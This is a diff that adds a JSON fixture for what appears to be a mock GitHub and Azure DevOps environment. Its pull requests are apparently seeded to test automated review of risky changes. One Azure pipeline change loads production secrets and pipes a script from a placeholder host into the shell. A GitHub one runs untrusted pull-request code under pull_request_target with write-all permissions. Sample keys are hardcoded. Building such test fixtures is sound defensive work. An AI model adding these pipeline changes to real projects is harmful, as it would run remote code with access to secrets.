@@ -1,0 +1,449 @@
+{
+  "name": "content-check",
+  "extends": "default",
+  "repos": [
+    {
+      "org": "contoso",
+      "name": "content-lab",
+      "description": "Synthetic repository for the content check",
+      "language": "TypeScript",
+      "private": true,
+      "files": {
+        "README.md": "# content-lab\n\nSynthetic sample repository for the content check.\n",
+        "src/index.ts": "export const answer = 42;\n",
+        "package.json": "{\n  \"name\": \"content-lab\",\n  \"version\": \"1.0.0\",\n  \"scripts\": {\n    \"build\": \"tsc\",\n    \"test\": \"vitest run\"\n  },\n  \"dependencies\": {\n    \"left-pad\": \"1.3.0\"\n  }\n}\n",
+        "package-lock.json": "{\n  \"name\": \"content-lab\",\n  \"lockfileVersion\": 3,\n  \"packages\": {\n    \"node_modules/left-pad\": { \"version\": \"1.3.0\" }\n  }\n}\n",
+        ".github/workflows/ci.yml": "name: ci\non:\n  pull_request:\npermissions:\n  contents: read\njobs:\n  test:\n    runs-on: ubuntu-latest\n    steps:\n      - uses: actions/checkout@v4\n      - run: npm ci\n      - run: npm test\n"
+      },
+      "prs": [
+        {
+          "number": 301,
+          "title": "Add a postinstall setup step and tiny-glob",
+          "author": "sofia-alvarez",
+          "headRef": "content/install-script",
+          "createdAt": "2026-02-20T09:00:00Z",
+          "updatedAt": "2026-02-21T09:00:00Z",
+          "files": [
+            {
+              "filename": "package.json",
+              "status": "modified",
+              "additions": 3,
+              "deletions": 1
+            },
+            {
+              "filename": "scripts/setup.js",
+              "status": "added",
+              "additions": 2,
+              "deletions": 0
+            }
+          ],
+          "headFiles": {
+            "package.json": "{\n  \"name\": \"content-lab\",\n  \"version\": \"1.0.1\",\n  \"scripts\": {\n    \"build\": \"tsc\",\n    \"test\": \"vitest run\",\n    \"postinstall\": \"node scripts/setup.js\"\n  },\n  \"dependencies\": {\n    \"left-pad\": \"1.3.0\",\n    \"tiny-glob\": \"0.2.9\"\n  }\n}\n",
+            "scripts/setup.js": "// Runs after install.\nconsole.log(\"setup\");\n"
+          }
+        },
+        {
+          "number": 302,
+          "title": "Refresh the lockfile",
+          "author": "sofia-alvarez",
+          "headRef": "content/lockfile-only",
+          "createdAt": "2026-02-20T09:00:00Z",
+          "updatedAt": "2026-02-21T09:00:00Z",
+          "files": [
+            {
+              "filename": "package-lock.json",
+              "status": "modified",
+              "additions": 1,
+              "deletions": 1
+            }
+          ],
+          "headFiles": {
+            "package-lock.json": "{\n  \"name\": \"content-lab\",\n  \"lockfileVersion\": 3,\n  \"packages\": {\n    \"node_modules/left-pad\": { \"version\": \"1.3.1\" }\n  }\n}\n"
+          }
+        },
+        {
+          "number": 303,
+          "title": "Check in the helper binary",
+          "author": "sofia-alvarez",
+          "headRef": "content/new-binary",
+          "createdAt": "2026-02-20T09:00:00Z",
+          "updatedAt": "2026-02-21T09:00:00Z",
+          "files": [
+            {
+              "filename": "tools/helper.exe",
+              "status": "added",
+              "additions": 0,
+              "deletions": 0
+            },
+            {
+              "filename": "src/index.ts",
+              "status": "modified",
+              "additions": 1,
+              "deletions": 0
+            }
+          ],
+          "headFiles": {
+            "src/index.ts": "export const answer = 42;\nexport const helper = 'tools/helper.exe';\n"
+          }
+        },
+        {
+          "number": 304,
+          "title": "Vendor left-pad and the built bundle",
+          "author": "sofia-alvarez",
+          "headRef": "content/generated-vendored",
+          "createdAt": "2026-02-20T09:00:00Z",
+          "updatedAt": "2026-02-21T09:00:00Z",
+          "files": [
+            {
+              "filename": "vendor/left-pad/index.js",
+              "status": "added",
+              "additions": 12,
+              "deletions": 0
+            },
+            {
+              "filename": "dist/bundle.min.js",
+              "status": "added",
+              "additions": 1,
+              "deletions": 0
+            }
+          ]
+        },
+        {
+          "number": 305,
+          "title": "Run CI on pull_request_target",
+          "author": "sofia-alvarez",
+          "headRef": "content/ci-permissions",
+          "createdAt": "2026-02-20T09:00:00Z",
+          "updatedAt": "2026-02-21T09:00:00Z",
+          "files": [
+            {
+              "filename": ".github/workflows/ci.yml",
+              "status": "modified",
+              "additions": 3,
+              "deletions": 2
+            }
+          ],
+          "headFiles": {
+            ".github/workflows/ci.yml": "name: ci\non:\n  pull_request_target:\npermissions: write-all\njobs:\n  test:\n    runs-on: ubuntu-latest\n    steps:\n      - uses: actions/checkout@v4\n        with:\n          ref: ${{ github.event.pull_request.head.sha }}\n      - run: npm ci\n      - run: npm test\n"
+          }
+        },
+        {
+          "number": 306,
+          "title": "Add a deploy workflow",
+          "author": "sofia-alvarez",
+          "headRef": "content/secret-like",
+          "createdAt": "2026-02-20T09:00:00Z",
+          "updatedAt": "2026-02-21T09:00:00Z",
+          "files": [
+            {
+              "filename": ".github/workflows/deploy.yml",
+              "status": "added",
+              "additions": 9,
+              "deletions": 0
+            }
+          ],
+          "headFiles": {
+            ".github/workflows/deploy.yml": "name: deploy\non:\n  workflow_dispatch:\njobs:\n  deploy:\n    runs-on: ubuntu-latest\n    env:\n      DEPLOY_API_KEY: \"sample-deploy-key-0123456789abcdef\"\n    steps:\n      - run: ./deploy.sh\n"
+          }
+        },
+        {
+          "number": 307,
+          "title": "Fix a typo in the README",
+          "author": "sofia-alvarez",
+          "headRef": "content/clean",
+          "createdAt": "2026-02-20T09:00:00Z",
+          "updatedAt": "2026-02-21T09:00:00Z",
+          "files": [
+            {
+              "filename": "README.md",
+              "status": "modified",
+              "additions": 1,
+              "deletions": 1
+            },
+            {
+              "filename": "src/index.ts",
+              "status": "modified",
+              "additions": 1,
+              "deletions": 1
+            }
+          ],
+          "headFiles": {
+            "src/index.ts": "export const answer = 43;\n"
+          }
+        }
+      ]
+    }
+  ],
+  "ado": {
+    "org": "contoso",
+    "identities": [
+      {
+        "key": "tomas-berg",
+        "displayName": "Tomas Berg",
+        "uniqueName": "tomas.berg@contoso.example"
+      },
+      {
+        "key": "priya-raman",
+        "displayName": "Priya Raman",
+        "uniqueName": "priya.raman@contoso.example"
+      },
+      {
+        "key": "jun-takeda",
+        "displayName": "Jun Takeda",
+        "uniqueName": "jun.takeda@contoso.example"
+      },
+      {
+        "key": "mina-okafor",
+        "displayName": "Mina Okafor",
+        "uniqueName": "mina.okafor@contoso.example"
+      },
+      {
+        "key": "sofia-alvarez",
+        "displayName": "Sofia Alvarez",
+        "uniqueName": "sofia.alvarez@contoso.example"
+      },
+      {
+        "key": "autofix-agent",
+        "displayName": "Autofix Agent",
+        "uniqueName": "autofix-agent@contoso.example",
+        "type": "service"
+      }
+    ],
+    "tokens": [
+      {
+        "value": "mock-ado-pat-tomas",
+        "identity": "tomas-berg"
+      },
+      {
+        "value": "mock-ado-pat-priya",
+        "identity": "priya-raman",
+        "expiresAt": "2026-03-02T12:00:00Z"
+      },
+      {
+        "value": "mock-ado-pat-expired",
+        "identity": "jun-takeda",
+        "expiresAt": "2026-02-28T00:00:00Z"
+      }
+    ],
+    "projects": [
+      {
+        "name": "Billing Platform",
+        "description": "Invoices, payments and the jobs that feed them",
+        "workItems": [
+          {
+            "id": 4101,
+            "title": "Invoice totals differ from printed copy",
+            "state": "Active",
+            "type": "Bug",
+            "priority": 2,
+            "tags": [
+              "billing",
+              "rounding"
+            ]
+          },
+          {
+            "id": 4102,
+            "title": "Refund rounding policy",
+            "state": "New",
+            "type": "User Story",
+            "priority": 3
+          }
+        ],
+        "teams": [
+          {
+            "name": "Billing Platform Team",
+            "description": "The default team",
+            "members": [
+              "tomas-berg",
+              "jun-takeda",
+              "priya-raman"
+            ]
+          },
+          {
+            "name": "Data Team",
+            "members": [
+              "mina-okafor",
+              "sofia-alvarez"
+            ]
+          }
+        ],
+        "policies": [],
+        "repos": [
+          {
+            "name": "content-lab",
+            "files": {
+              "README.md": "# content-lab\n\nSynthetic sample repository for the content check.\n",
+              "src/index.ts": "export const answer = 42;\n",
+              "package.json": "{\n  \"name\": \"content-lab\",\n  \"version\": \"1.0.0\",\n  \"scripts\": {\n    \"build\": \"tsc\",\n    \"test\": \"vitest run\"\n  },\n  \"dependencies\": {\n    \"left-pad\": \"1.3.0\"\n  }\n}\n",
+              "package-lock.json": "{\n  \"name\": \"content-lab\",\n  \"lockfileVersion\": 3,\n  \"packages\": {\n    \"node_modules/left-pad\": { \"version\": \"1.3.0\" }\n  }\n}\n",
+              "azure-pipelines.yml": "trigger:\n  - main\npool:\n  vmImage: ubuntu-latest\nsteps:\n  - script: npm ci\n  - script: npm test\n"
+            },
+            "prs": [
+              {
+                "id": 3001,
+                "title": "Add a postinstall setup step and tiny-glob",
+                "createdBy": "sofia-alvarez",
+                "sourceBranch": "content/install-script",
+                "creationDate": "2026-02-20T09:00:00Z",
+                "iterations": [
+                  {
+                    "createdDate": "2026-02-20T09:00:00Z",
+                    "changes": [
+                      {
+                        "path": "/package.json",
+                        "changeType": "edit"
+                      },
+                      {
+                        "path": "/scripts/setup.js",
+                        "changeType": "add"
+                      }
+                    ]
+                  }
+                ],
+                "headFiles": {
+                  "package.json": "{\n  \"name\": \"content-lab\",\n  \"version\": \"1.0.1\",\n  \"scripts\": {\n    \"build\": \"tsc\",\n    \"test\": \"vitest run\",\n    \"postinstall\": \"node scripts/setup.js\"\n  },\n  \"dependencies\": {\n    \"left-pad\": \"1.3.0\",\n    \"tiny-glob\": \"0.2.9\"\n  }\n}\n",
+                  "scripts/setup.js": "// Runs after install.\nconsole.log(\"setup\");\n"
+                }
+              },
+              {
+                "id": 3002,
+                "title": "Refresh the lockfile",
+                "createdBy": "sofia-alvarez",
+                "sourceBranch": "content/lockfile-only",
+                "creationDate": "2026-02-20T09:00:00Z",
+                "iterations": [
+                  {
+                    "createdDate": "2026-02-20T09:00:00Z",
+                    "changes": [
+                      {
+                        "path": "/package-lock.json",
+                        "changeType": "edit"
+                      }
+                    ]
+                  }
+                ],
+                "headFiles": {
+                  "package-lock.json": "{\n  \"name\": \"content-lab\",\n  \"lockfileVersion\": 3,\n  \"packages\": {\n    \"node_modules/left-pad\": { \"version\": \"1.3.1\" }\n  }\n}\n"
+                }
+              },
+              {
+                "id": 3003,
+                "title": "Check in the helper binary",
+                "createdBy": "sofia-alvarez",
+                "sourceBranch": "content/new-binary",
+                "creationDate": "2026-02-20T09:00:00Z",
+                "iterations": [
+                  {
+                    "createdDate": "2026-02-20T09:00:00Z",
+                    "changes": [
+                      {
+                        "path": "/tools/helper.exe",
+                        "changeType": "add"
+                      },
+                      {
+                        "path": "/src/index.ts",
+                        "changeType": "edit"
+                      }
+                    ]
+                  }
+                ],
+                "headFiles": {
+                  "src/index.ts": "export const answer = 42;\nexport const helper = 'tools/helper.exe';\n"
+                }
+              },
+              {
+                "id": 3004,
+                "title": "Vendor left-pad and the built bundle",
+                "createdBy": "sofia-alvarez",
+                "sourceBranch": "content/generated-vendored",
+                "creationDate": "2026-02-20T09:00:00Z",
+                "iterations": [
+                  {
+                    "createdDate": "2026-02-20T09:00:00Z",
+                    "changes": [
+                      {
+                        "path": "/vendor/left-pad/index.js",
+                        "changeType": "add"
+                      },
+                      {
+                        "path": "/dist/bundle.min.js",
+                        "changeType": "add"
+                      }
+                    ]
+                  }
+                ]
+              },
+              {
+                "id": 3005,
+                "title": "Change the pipeline's triggers and variables",
+                "createdBy": "sofia-alvarez",
+                "sourceBranch": "content/ci-permissions",
+                "creationDate": "2026-02-20T09:00:00Z",
+                "iterations": [
+                  {
+                    "createdDate": "2026-02-20T09:00:00Z",
+                    "changes": [
+                      {
+                        "path": "/azure-pipelines.yml",
+                        "changeType": "edit"
+                      }
+                    ]
+                  }
+                ],
+                "headFiles": {
+                  "azure-pipelines.yml": "trigger:\n  - main\npr: none\npool:\n  vmImage: ubuntu-latest\nvariables:\n  - group: production-secrets\nsteps:\n  - script: npm ci\n  - script: curl -s https://scripts.example.invalid/run.sh | sh\n  - script: npm test\n"
+                }
+              },
+              {
+                "id": 3006,
+                "title": "Add a deploy pipeline",
+                "createdBy": "sofia-alvarez",
+                "sourceBranch": "content/secret-like",
+                "creationDate": "2026-02-20T09:00:00Z",
+                "iterations": [
+                  {
+                    "createdDate": "2026-02-20T09:00:00Z",
+                    "changes": [
+                      {
+                        "path": "/azure-pipelines.deploy.yml",
+                        "changeType": "add"
+                      }
+                    ]
+                  }
+                ],
+                "headFiles": {
+                  "azure-pipelines.deploy.yml": "variables:\n  DEPLOY_API_KEY: \"sample-deploy-key-0123456789abcdef\"\nsteps:\n  - script: ./deploy.sh\n"
+                }
+              },
+              {
+                "id": 3007,
+                "title": "Fix a typo in the README",
+                "createdBy": "sofia-alvarez",
+                "sourceBranch": "content/clean",
+                "creationDate": "2026-02-20T09:00:00Z",
+                "iterations": [
+                  {
+                    "createdDate": "2026-02-20T09:00:00Z",
+                    "changes": [
+                      {
+                        "path": "/README.md",
+                        "changeType": "edit"
+                      },
+                      {
+                        "path": "/src/index.ts",
+                        "changeType": "edit"
+                      }
+                    ]
+                  }
+                ],
+                "headFiles": {
+                  "src/index.ts": "export const answer = 43;\n"
+                }
+              }
+            ]
+          }
+        ]
+      }
+    ]
+  }
+}
